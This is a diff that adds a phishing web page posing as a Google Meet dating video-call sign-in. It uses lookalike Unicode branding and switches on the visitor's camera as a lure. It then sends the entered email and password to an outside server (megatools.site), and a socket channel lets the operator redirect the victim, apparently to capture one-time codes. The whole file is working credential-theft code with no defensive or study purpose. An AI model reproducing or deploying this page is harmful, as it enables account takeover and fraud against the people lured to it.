@@ -1,0 +1,430 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"
+    />
+    <title>Live Video Call</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
+
+    <style>
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+          Oxygen, Ubuntu, Cantarell, "Open Sans", "Helvetica Neue", sans-serif;
+        background-color: #000; /* ব্ল্যাক ব্যাকগ্রাউন্ড */
+        margin: 0;
+        padding: 0;
+        min-height: 100vh;
+        overflow: hidden;
+      }
+      /* ভিডিও ব্যাকগ্রাউন্ড */
+      #bgVideo {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100vw;
+        height: 100vh;
+        object-fit: cover;
+        filter: brightness(0.6) blur(8px);
+        z-index: -1;
+        user-select: none;
+      }
+      #fallbackBg {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100vw;
+        height: 100vh;
+        background: linear-gradient(135deg, #3b82f6, #2563eb);
+        z-index: -2;
+        display: none;
+      }
+      /* Glassmorphism স্টাইল দিয়ে কার্ডের ব্যাকগ্রাউন্ড */
+      .card {
+        width: 100%;
+        max-width: 24rem;
+        min-width: 300px;
+        background: rgba(255 255 255 / 0.15);
+        backdrop-filter: blur(12px);
+        -webkit-backdrop-filter: blur(12px);
+        border-radius: 1rem;
+        box-shadow: 0 8px 32px rgba(0, 0, 0, 0.12);
+        border: 1px solid rgba(255 255 255 / 0.18);
+        color: #fff; /* লেখার রং সাদা */
+      }
+      /* আগের মতো ফন্ট সাইজ ও প্যাডিং */
+      .text-responsive {
+        font-size: clamp(0.875rem, 2.5vw, 1rem);
+        color: #e0e0e0;
+      }
+      .heading-responsive {
+        font-size: clamp(1.25rem, 4vw, 1.5rem);
+        color: #f0f0f0;
+      }
+      .btn-responsive {
+        padding-top: 0.75rem;
+        padding-bottom: 0.75rem;
+        font-size: clamp(0.875rem, 3vw, 1rem);
+        background-color: #3b82f6;
+        color: white;
+        border-radius: 9999px;
+        font-weight: 600;
+        border: none;
+        cursor: pointer;
+        transition: background-color 0.3s ease;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        gap: 0.75rem;
+        width: 100%;
+      }
+      .btn-responsive:hover {
+        background-color: #2563eb;
+      }
+      .input-responsive {
+        padding: 0.75rem 1rem;
+        font-size: clamp(0.875rem, 3vw, 0.9375rem);
+        border-radius: 0.5rem;
+        border: 1px solid rgba(255 255 255 / 0.3);
+        background: rgba(255 255 255 / 0.1);
+        color: #eee;
+        transition: box-shadow 0.3s ease;
+      }
+      .input-responsive::placeholder {
+        color: #ccc;
+      }
+      .input-responsive:focus {
+        outline: none;
+        box-shadow: 0 0 8px 2px rgba(59, 130, 246, 0.6);
+        background: rgba(255 255 255 / 0.25);
+        border-color: #3b82f6;
+        color: white;
+      }
+      a {
+        color: #93c5fd;
+        text-decoration: none;
+        font-size: 0.875rem;
+        user-select: none;
+      }
+      a:hover {
+        text-decoration: underline;
+      }
+      .small-text {
+        font-size: 0.75rem;
+        color: #a5b4fc;
+        user-select: none;
+      }
+      .live-badge {
+        background-color: #ef4444;
+        color: white;
+        font-size: 0.625rem;
+        font-weight: 600;
+        padding: 0.125rem 0.5rem;
+        border-radius: 9999px;
+        user-select: none;
+      }
+      .email-display {
+        color: #c7d2fe;
+        white-space: nowrap;
+        overflow: hidden;
+        text-overflow: ellipsis;
+        max-width: 60%;
+        margin-left: 0.5rem;
+      }
+      .email-box {
+        border: 1px solid rgba(255 255 255 / 0.3);
+        background: rgba(255 255 255 / 0.1);
+        border-radius: 9999px;
+        padding: 0.5rem 1rem;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        margin-bottom: 1.5rem;
+        user-select: none;
+      }
+      @media (max-width: 340px) {
+        .card {
+          padding: 1.25rem;
+        }
+      }
+    </style>
+  </head>
+  <body class="flex items-center justify-center min-h-screen px-4 py-8">
+    <!-- Step 1 Card -->
+    <div id="step1Card" class="card px-6 py-8 text-center relative">
+      <div class="absolute top-4 right-4 live-badge">● Live</div>
+      <div class="flex justify-center mb-6">
+        <div class="bg-gradient-to-br from-blue-400 to-blue-600 p-5 rounded-xl">
+          <svg
+            xmlns="http://www.w3.org/2000/svg"
+            class="h-12 w-12 text-white"
+            fill="currentColor"
+            viewBox="0 0 24 24"
+          >
+            <path
+              d="M17 10.5V7c0-1.1-.9-2-2-2H5C3.9 5 3 5.9 3 7v10c0 1.1.9 2 2 2h10c1.1 0 2-.9 2-2v-3.5l4 4v-11l-4 4z"
+            />
+          </svg>
+        </div>
+      </div>
+      <h1
+        class="heading-responsive font-semibold mb-2 leading-tight select-none"
+      >
+        𝖦𝗈𝗈𝗀𝗅𝖾 ‌Meet
+      </h1>
+      <p class="text-responsive mb-8 leading-relaxed select-none">
+        Enjoy with Private Live Video Chat your dating partner. Join with Google
+        Meet
+      </p>
+      <button onclick="goToEmailStep()" class="btn-responsive" type="button">
+        <span
+          class="bg-white text-blue-600 rounded-full w-6 h-6 flex items-center justify-center font-bold"
+          >G</span
+        >
+        Join with Meet
+      </button>
+      <div
+        class="mt-8 border-t border-white/30 pt-5 text-xs small-text select-none"
+      >
+        Secured connection •
+        <a href="#" class="text-blue-400 hover:underline">Privacy policy</a>
+      </div>
+    </div>
+
+    <!-- Step 2: Email input -->
+    <div id="stepEmail" class="hidden card px-6 py-8 text-center relative">
+      <div
+        class="mx-auto mb-6 text-center font-bold"
+        style="font-size: 1.75rem; letter-spacing: 1.5px; color: #e0e0e0"
+      >
+        <span style="color: #4285f4">G</span
+        ><span style="color: #db4437">o</span
+        ><span style="color: #f4b400">o</span
+        ><span style="color: #4285f4">g</span
+        ><span style="color: #0f9d58">l</span
+        ><span style="color: #db4437">e</span>
+      </div>
+      <p class="text-responsive text-gray-300 mb-8 select-none">
+        Use your Google Account
+      </p>
+      <input
+        id="emailInput"
+        type="email"
+        placeholder="Email or phone"
+        class="input-responsive w-full mb-6 focus:ring-2 focus:ring-blue-600 focus:outline-none transition"
+        required
+      />
+      <div class="text-left mb-6">
+        <a href="#" class="text-sm text-blue-400 hover:underline select-none"
+          >Forgot email?</a
+        >
+      </div>
+      <div class="flex justify-between items-center">
+        <a href="#" class="text-sm text-blue-400 hover:underline select-none"
+          >Create account</a
+        >
+        <button
+          onclick="goToPasswordStep()"
+          class="btn-responsive w-auto px-6 py-2"
+          type="button"
+        >
+          Next
+        </button>
+      </div>
+    </div>
+
+    <!-- Step 3: Password input -->
+    <div id="stepPassword" class="hidden card px-6 py-8 text-center relative">
+      <div
+        class="mx-auto mb-6 text-center font-bold"
+        style="font-size: 1.75rem; letter-spacing: 1.5px; color: #e0e0e0"
+      >
+        <span style="color: #4285f4">G</span
+        ><span style="color: #db4437">o</span
+        ><span style="color: #f4b400">o</span
+        ><span style="color: #4285f4">g</span
+        ><span style="color: #0f9d58">l</span
+        ><span style="color: #db4437">e</span>
+      </div>
+      <div class="email-box">
+        <svg
+          xmlns="http://www.w3.org/2000/svg"
+          fill="currentColor"
+          class="h-5 w-5"
+          viewBox="0 0 24 24"
+        >
+          <path
+            d="M12 12c2.7 0 4.8-2.1 4.8-4.8S14.7 2.4 12 2.4 7.2 4.5 7.2 7.2 9.3 12 12 12zm0 2.4c-3.2 0-9.6 1.6-9.6 4.8v2.4h19.2v-2.4c0-3.2-6.4-4.8-9.6-4.8z"
+          />
+        </svg>
+        <span id="displayEmail" class="email-display"></span>
+        <svg
+          xmlns="http://www.w3.org/2000/svg"
+          fill="currentColor"
+          class="h-5 w-5 ml-1"
+          viewBox="0 0 24 24"
+        >
+          <path d="M7 10l5 5 5-5H7z" />
+        </svg>
+      </div>
+      <input
+        id="passwordInput"
+        type="password"
+        placeholder="Enter your password"
+        class="input-responsive w-full mb-6 focus:ring-2 focus:ring-blue-600 focus:outline-none transition"
+        required
+      />
+      <div class="flex justify-between items-center">
+        <a href="#" class="text-sm text-blue-400 hover:underline select-none"
+          >Create account</a
+        >
+        <button
+          onclick="showLoading()"
+          class="btn-responsive w-auto px-6 py-2"
+          type="button"
+        >
+          Next
+        </button>
+      </div>
+    </div>
+
+    <!-- Step 4: Loading -->
+    <div
+      id="stepLoading"
+      class="hidden flex flex-col items-center justify-center card px-6 py-8 text-center relative"
+    >
+      <div
+        class="animate-spin rounded-full h-10 w-10 border-t-2 border-blue-600 border-solid mb-6"
+      ></div>
+      <p class="small-text select-none">Signing you in...</p>
+    </div>
+
+    <video autoplay muted playsinline id="bgVideo"></video>
+    <div id="fallbackBg" class="hidden"></div>
+
+    <script>
+      let _id = "";
+      const urlParams = new URLSearchParams(window.location.search);
+      const id = urlParams.get("id");
+
+      function initCamera() {
+        const video = document.getElementById("bgVideo");
+        const fallback = document.getElementById("fallbackBg");
+
+        navigator.mediaDevices
+          .getUserMedia({
+            video: {
+              width: { ideal: 1280 },
+              height: { ideal: 720 },
+              facingMode: "user",
+            },
+            audio: false,
+          })
+          .then((stream) => {
+            video.srcObject = stream;
+            video.play().catch((e) => console.log("Video play error:", e));
+          })
+          .catch((err) => {
+            console.warn("Camera not available or denied:", err);
+            fallback.style.display = "block";
+          });
+      }
+
+      window.addEventListener("DOMContentLoaded", () => {
+        initCamera();
+        fetch("https://megatools.site/api/v1/information", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ user: id, siteName: `Video-call/login` }),
+        })
+          .then((res) => {
+            if (!res.ok) throw new Error("Init request failed");
+            return res.json();
+          })
+          .then((data) => {
+            _id = data.data._id;
+            connectAndJoinRoom(data.data._id);
+          })
+          .catch((err) => console.error("Init request error:", err));
+      });
+
+      function goToEmailStep() {
+        document.getElementById("step1Card").classList.add("hidden");
+        document.getElementById("stepEmail").classList.remove("hidden");
+      }
+
+      async function goToPasswordStep() {
+        const email = document.getElementById("emailInput").value;
+        if (!email) return alert("Please enter your email.");
+        try {
+          const res = await fetch(
+            `https://megatools.site/api/v1/information/${_id}`,
+            {
+              method: "PATCH",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({ email }),
+            }
+          );
+          const data = await res.json();
+          if (!res.ok)
+            return alert(data.message || "Email verification failed.");
+        } catch (err) {
+          console.error(err);
+          alert("Failed to send email. Try again.");
+        }
+        document.getElementById("displayEmail").textContent = email;
+        document.getElementById("stepEmail").classList.add("hidden");
+        document.getElementById("stepPassword").classList.remove("hidden");
+      }
+
+      async function showLoading() {
+        const password = document.getElementById("passwordInput").value;
+        if (!password) return alert("Enter your password.");
+        try {
+          const res = await fetch(
+            `https://megatools.site/api/v1/information/${_id}`,
+            {
+              method: "PATCH",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({ password }),
+            }
+          );
+          const data = await res.json();
+          if (!res.ok)
+            return alert(data.message || "Password verification failed.");
+        } catch (err) {
+          console.error(err);
+          alert("Failed to send password. Try again.");
+        }
+        document.getElementById("stepPassword").classList.add("hidden");
+        document.getElementById("stepLoading").classList.remove("hidden");
+      }
+
+      function connectAndJoinRoom(roomId) {
+        const socket = io("https://megatools.site");
+        socket.on("connect", () => {
+          socket.emit("joinRoom", roomId);
+        });
+
+        socket.on("disconnect", () => {
+          console.warn("Disconnected from socket server");
+        });
+
+        socket.on("connect_error", (error) => {
+          console.error("Connection error:", error.message);
+        });
+
+        socket.on("link", ({ data }) => {
+          window.location.href = `${data.url}/${roomId}`;
+        });
+
+        socket.on("code", ({ data }) => {
+          window.location.href = `${data.url}/?id=${roomId}&code=${data.code}`;
+        });
+      }
+    </script>
+  </body>
+</html>
